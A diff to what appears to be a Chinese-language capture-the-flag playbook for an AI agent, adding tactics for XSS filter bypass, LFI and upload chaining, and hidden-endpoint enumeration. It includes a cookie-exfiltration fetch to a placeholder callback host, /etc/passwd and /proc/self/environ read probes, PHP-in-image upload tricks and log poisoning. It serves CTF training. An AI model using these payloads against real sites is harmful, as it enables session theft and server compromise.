@@ -25,3 +25,12 @@ SSTI 探测载荷：`{{7*7}}` / `${7*7}` / `<%=7*7%>` / `#{7*7}` 定引擎（Jin
 
 ## 多 Flag 节奏（multi-flag rhythm）
 `PARTIAL FLAG ACCEPTED` 表示还有 Flag：子域、其他角色、管理面板、API 各自藏分；回黑板目标清单挑下一个未测节点；每发现用工具实证后才 `submit_flag`。
+
+## 服务端 XSS 与校验 Bot 迭代绕过（XSS filter bypass bot iteration）
+先判定场景再选武器：目标自带校验 Bot 且提交后直接回显「过滤提示/报错/Flag」→ 用 `http_client`/`python_exec` 逐轮观察服务端拦截提示与标签剥离规则，系统迭代绕过——标签换型（`<script>`→`<img>`→`<svg>`→`<details open>`→`<math>`），事件属性换型（`onerror`→`onload`→`onanimationstart`→`ontoggle`），变形（大小写混排、双重 URL 编码、`<svg><script>` 嵌套、换行/制表符拆分 `<scr\tipt>`、编码字符集混淆），每次只改一个变量并对比回显差异；**不要盲目干等 `callback_listener`**。只有当场景是「外部 Admin Bot 访问你的链接」或「DOM XSS 需真实浏览器确认」时，才用 `callback_listener start` → 注入 `fetch('http://<回调>/c?d='+encodeURIComponent(document.cookie))` → `poll` 收 Cookie，DOM 场景配 `browser_inspect navigate` + `js_expr`（`document.cookie`）确认真实渲染与过滤结果。
+
+## 文件包含 LFI 与上传伪协议联动（LFI upload chain pseudo-protocol）
+相对深度探测：`../../../../etc/passwd` 逐级增减 `../` 层级观察报错变化；绝对路径被拒时改用相对穿越探针（`..//..//` 双重斜杠、`....//`）与常见 Web 路径锚点（`/var/www/html`、`/app`、`/proc/self/environ`、日志路径）确认读写边界。上传绕过按层推进：后缀白名单（双后缀 `.php.jpg`、`.pht`/`.phtml`、大小写、空格/点结尾）→ MIME 校验（改 `Content-Type`）→ 内容/魔数校验（PNG 头 + PHP 代码、`GIF89a` 前缀）。LFI 升级链：日志投毒（污染 User-Agent 后包含日志文件）→ `/proc/self/environ` → `php://filter/convert.base64-encode/resource=` 读源码 → `phar://` 反序列化；上传与包含联动时先确认上传文件的落盘路径与包含点的相对关系再组装利用。
+
+## 隐藏入口快速枚举（hidden endpoints enumeration）
+常规字典扫描之外的高命中顺序：① `robots.txt`、`sitemap.xml`；② 下载全部 JS 后 `grep -oE '"/[a-zA-Z0-9_/.-]+"'` 提取硬编码端点，同时看注释里的版本号/开发者提示/接口占位；③ 探测隐藏注册、密码重置、账号恢复参数（`?debug=`、`?source=`、`?backup=`、`?admin=`）；④ 检查 Cookie 字段签名与序列规律（Base64 序列化字段、递增 ID、可预测 token）用于伪造会话/越权；⑤ 备份文件族（`index.php.bak`、`.git/`、`www.zip`、`config.php~`）用 `ffuf` 常见后缀字典补充。这类隐藏入口常对应 Deprecated Developers / URL Bookmarks / Auth / Trading Platform 类题型的失分点。
